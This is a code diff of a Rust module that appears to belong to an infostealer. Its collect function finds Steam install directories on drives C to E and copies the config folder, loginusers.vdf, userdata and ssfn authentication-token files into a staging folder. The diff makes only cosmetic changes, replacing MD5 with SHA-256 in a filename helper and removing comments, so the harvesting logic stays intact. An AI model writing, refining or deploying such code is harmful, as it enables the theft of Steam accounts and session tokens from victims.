@@ -1,15 +1,13 @@
 use std::fs;
 use std::path::{Path, PathBuf};
-use md5::{Md5, Digest};
+use sha2::{Sha256, Digest};
 
 pub fn collect(base: &PathBuf) -> String {
     let mut out = String::new();
     let mut steam_dirs: Vec<PathBuf> = vec![];
 
-    // стандартные пути
     if let Some(p) = dirs::data_dir() { steam_dirs.push(p.join("Steam")); }
     if let Some(p) = dirs::data_local_dir() { steam_dirs.push(p.join("Steam")); }
-    // Program Files
     for drive in ["C:", "D:", "E:"] {
         steam_dirs.push(PathBuf::from(format!("{}\\Program Files (x86)\\Steam", drive)));
         steam_dirs.push(PathBuf::from(format!("{}\\Program Files\\Steam", drive)));
@@ -18,7 +16,6 @@ pub fn collect(base: &PathBuf) -> String {
 
     for root in steam_dirs {
         if !root.exists() { continue; }
-        // config
         let cfg = root.join("config");
         if cfg.exists() {
             let dest = base.join(format!("steam_config_{}", unique_suffix(&cfg)));
@@ -26,7 +23,6 @@ pub fn collect(base: &PathBuf) -> String {
                 out.push_str(&format!("\n[steam] config -> {}", dest.display()));
             }
         }
-        // ssfn / loginusers.vdf / userdata
         let loginusers = root.join("config").join("loginusers.vdf");
         if loginusers.exists() {
             let _ = fs::copy(&loginusers, base.join("steam_loginusers.vdf"));
@@ -38,7 +34,6 @@ pub fn collect(base: &PathBuf) -> String {
                 out.push_str(&format!("\n[steam] userdata -> {}", dest.display()));
             }
         }
-        // ssfn* файлы (auth tokens)
         if let Ok(rd) = fs::read_dir(&root) {
             for e in rd.flatten() {
                 let n = e.file_name().to_string_lossy().to_string();
@@ -53,7 +48,7 @@ pub fn collect(base: &PathBuf) -> String {
 }
 
 fn unique_suffix(p: &Path) -> String {
-    let mut h = Md5::new();
+    let mut h = Sha256::new();
     h.update(p.to_string_lossy().as_bytes());
     format!("{:x}", h.finalize())[..8].to_string()
 }
